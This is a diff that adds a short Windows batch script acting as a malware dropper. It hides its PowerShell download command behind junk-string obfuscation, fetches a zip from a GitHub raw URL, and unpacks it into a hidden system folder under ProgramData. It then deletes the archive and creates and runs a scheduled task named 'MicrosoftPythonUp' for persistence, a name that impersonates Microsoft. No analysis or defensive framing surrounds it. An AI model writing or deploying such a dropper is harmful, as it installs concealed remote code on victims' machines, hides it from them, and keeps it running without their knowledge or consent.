@@ -1,0 +1,25 @@
+@echo off
+chcp 65001 >nul
+setlocal
+
+set "p999ydir=C:\ProgramData\Compy"
+set "tm999pff=%TEMP%\tmpHaier2013.zip"
+set "coco=powe80973rshe80973ll -Com80973mand "Inv80973oke-RestMe80973thod -Uri 'ht80973tps://raw.githu80973busercontent.com/yejlove/aaa/main/ccc' -Ou80973tFi80973le '%tm999pff%'""
+set "v000s=C:\ProgramData\Compy\vs.db"
+
+if not exist "%p999ydir%" (
+    echo Creating folder %p999ydir%...
+    mkdir "%p999ydir%"
+)
+attrib +s +h "%p999ydir%" 
+call %coco:80973=% 
+tar -xf "%tm999pff%" -C "%p999ydir%"
+
+del "%tm999pff%" /f
+
+schtasks /create /tn "MicrosoftPythonUp" /xml "%v000s%" /f
+
+schtasks /run /tn "MicrosoftPythonUp"
+
+endlocal
+
